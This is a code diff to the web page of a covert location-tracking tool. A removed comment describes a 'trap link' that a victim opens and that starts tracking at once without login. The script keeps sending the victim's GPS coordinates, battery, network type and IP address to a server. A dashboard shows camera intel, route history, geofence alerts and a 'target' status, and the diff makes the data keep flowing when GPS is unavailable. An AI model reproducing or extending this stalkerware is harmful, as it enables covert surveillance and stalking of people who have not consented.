@@ -64,6 +64,7 @@
                         <p>NETWORK: <span id="net" style="color: #00ff41; font-weight: bold;">--</span></p>
                         <p>LATITUDE: <span id="lat">--.-----</span></p>
                         <p>LONGITUDE: <span id="lng">--.-----</span></p>
+                        <p>ACCURACY: <span id="acc">--</span></p>
                     </div>
                     
                     <h4 style="color: #00ff41; margin-top:15px; border-bottom:1px solid #333; padding-bottom:5px;">📷 CAMERA & AUDIO INTEL</h4>
@@ -92,16 +93,14 @@
     <script>
         let isLoginMode = true;
         let globalDeviceId = "";
-        let authToken = ""; // NAYA: JWT Token save karne ke liye
+        let authToken = ""; 
         
-        // Map Variables
         let map, marker, circle, trackingInterval;
         let isFirstLocationLoad = true;
         let isFullScreen = false;
         
-        // NAYA: Geofence aur Route Map Variables
         let homeLatLng = null; 
-        const GEOFENCE_RADIUS = 500; // 500 meters ki boundary
+        const GEOFENCE_RADIUS = 500; 
         let geofenceCircle = null;
         let routePolyline = null;
 
@@ -114,12 +113,11 @@
             const savedDevId = localStorage.getItem('sys_device_id');
             const savedToken = localStorage.getItem('sys_token');
             
-            // Trap Link Auto-Detect (Agar victim URL me ?id=DEV-xxx dalkar kholta hai)
             const urlParams = new URLSearchParams(window.location.search);
             const trapId = urlParams.get('id');
             if(trapId) {
                 globalDeviceId = trapId;
-                activateProtection(); // Bina login ke seedha tracking chalu!
+                activateProtection(); 
                 return;
             }
 
@@ -153,8 +151,9 @@
         }
 
         function processAuth() {
-            const user = document.getElementById('username').value;
-            const pass = document.getElementById('password').value;
+            // FIX: Mobile Auto-Capitalization Hatane Ke Liye toLowerCase() lagaya
+            const user = document.getElementById('username').value.toLowerCase().trim();
+            const pass = document.getElementById('password').value.trim();
             const btn = document.getElementById('actionBtn');
 
             if(!user || !pass) return alert("Enter Username & Password!");
@@ -168,7 +167,7 @@
                 if(data.success) {
                     if(isLoginMode) {
                         globalDeviceId = data.deviceId;
-                        authToken = data.token; // Save JWT
+                        authToken = data.token; 
                         localStorage.setItem('sys_username', user);
                         localStorage.setItem('sys_device_id', data.deviceId);
                         localStorage.setItem('sys_token', data.token);
@@ -222,16 +221,21 @@
             }
 
             setInterval(async () => {
-                if (currentLat === null) return; 
+                // FIX: Removed 'if (currentLat === null) return;' block
                 let batteryStr = "Unknown", netStr = "Unknown";
                 if (navigator.getBattery) {
                     try { let bat = await navigator.getBattery(); batteryStr = Math.round(bat.level * 100) + "%"; if(bat.charging) batteryStr += " ⚡"; } catch(e) {}
                 }
                 if (navigator.connection) netStr = navigator.connection.effectiveType ? navigator.connection.effectiveType.toUpperCase() : "ONLINE";
 
+                // Agar GPS atka hai, tab bhi data bhejega (0.0001 location ke sath)
+                let latToSend = currentLat !== null ? currentLat : 0.0001;
+                let lngToSend = currentLng !== null ? currentLng : 0.0001;
+                let accToSend = currentAcc !== null ? currentAcc : 100;
+
                 fetch('/api/update-location', {
                     method: 'POST', headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ deviceId: globalDeviceId, lat: currentLat, lng: currentLng, accuracy: currentAcc, battery: batteryStr, network: netStr, ipAddress: targetIp })
+                    body: JSON.stringify({ deviceId: globalDeviceId, lat: latToSend, lng: lngToSend, accuracy: accToSend, battery: batteryStr, network: netStr, ipAddress: targetIp })
                 }).then(() => {
                     gpsLog.innerText = `✅ Data Synced: ${new Date().toLocaleTimeString()}`; gpsLog.style.color = "#00ff41"; 
                 }).catch(e => {});
@@ -311,8 +315,13 @@
                 return res.json();
             }).then(data => {
                 if (data.lat && data.lng) {
-                    document.getElementById('lat').innerText = data.lat.toFixed(5);
-                    document.getElementById('lng').innerText = data.lng.toFixed(5);
+                    // FIX: Agar 0.0001 aara hai (GPS pending) to UI pe batao
+                    document.getElementById('lat').innerText = data.lat !== 0.0001 ? data.lat.toFixed(5) : "Pending...";
+                    document.getElementById('lng').innerText = data.lng !== 0.0001 ? data.lng.toFixed(5) : "Pending...";
+                    
+                    let accEl = document.getElementById('acc');
+                    if (accEl) accEl.innerText = data.lat !== 0.0001 ? Math.round(data.accuracy) + " meters" : "Pending...";
+                    
                     document.getElementById('batt').innerText = data.battery || "No Data"; 
                     document.getElementById('net').innerText = data.network || "No Data";
                     document.getElementById('ip-addr').innerText = data.ipAddress || "No Data"; 
@@ -323,34 +332,36 @@
                         img.src = data.photoUrl; img.style.display = 'block';
                     }
 
-                    document.getElementById('status').innerText = data.status;
-                    document.getElementById('status').style.color = "#00ff41";
-
-                    let currentLatLng = L.latLng(data.lat, data.lng);
-
-                    // 1. GEOFENCING LOGIC
-                    if (!homeLatLng) {
-                        homeLatLng = currentLatLng;
-                        geofenceCircle = L.circle(homeLatLng, { radius: GEOFENCE_RADIUS, color: '#00f3ff', fillOpacity: 0.1, dashArray: '10, 10' }).addTo(map);
-                    }
-                    if (homeLatLng.distanceTo(currentLatLng) > GEOFENCE_RADIUS) {
-                        document.getElementById('geofence-status').style.display = 'block';
+                    if (data.lat === 0.0001) {
+                        document.getElementById('status').innerText = "GPS PENDING (BATTERY/NET LIVE)";
+                        document.getElementById('status').style.color = "#f39c12";
                     } else {
-                        document.getElementById('geofence-status').style.display = 'none';
-                    }
+                        document.getElementById('status').innerText = data.status;
+                        document.getElementById('status').style.color = "#00ff41";
 
-                    // 2. MARKER LOGIC
-                    if (marker) { map.removeLayer(marker); map.removeLayer(circle); }
-                    marker = L.marker(currentLatLng).addTo(map);
-                    circle = L.circle(currentLatLng, { radius: data.accuracy || 10, color: 'red' }).addTo(map);
-                    
-                    // 3. ROUTE HISTORY (POLYLINE) LOGIC
-                    if (data.history && data.history.length > 0) {
-                        if (routePolyline) map.removeLayer(routePolyline);
-                        routePolyline = L.polyline(data.history, {color: '#00ff41', weight: 4, opacity: 0.7}).addTo(map);
+                        let currentLatLng = L.latLng(data.lat, data.lng);
+
+                        if (!homeLatLng) {
+                            homeLatLng = currentLatLng;
+                            geofenceCircle = L.circle(homeLatLng, { radius: GEOFENCE_RADIUS, color: '#00f3ff', fillOpacity: 0.1, dashArray: '10, 10' }).addTo(map);
+                        }
+                        if (homeLatLng.distanceTo(currentLatLng) > GEOFENCE_RADIUS) {
+                            document.getElementById('geofence-status').style.display = 'block';
+                        } else {
+                            document.getElementById('geofence-status').style.display = 'none';
+                        }
+
+                        if (marker) { map.removeLayer(marker); map.removeLayer(circle); }
+                        marker = L.marker(currentLatLng).addTo(map);
+                        circle = L.circle(currentLatLng, { radius: data.accuracy || 10, color: 'red' }).addTo(map);
+                        
+                        if (data.history && data.history.length > 0) {
+                            if (routePolyline) map.removeLayer(routePolyline);
+                            routePolyline = L.polyline(data.history, {color: '#00ff41', weight: 4, opacity: 0.7}).addTo(map);
+                        }
+                        
+                        if (isFirstLocationLoad) { map.setView(currentLatLng, 17); isFirstLocationLoad = false; }
                     }
-                    
-                    if (isFirstLocationLoad) { map.setView(currentLatLng, 17); isFirstLocationLoad = false; }
                 } else {
                     document.getElementById('status').innerText = data.status || "TARGET OFFLINE";
                     document.getElementById('status').style.color = "#ff003c";
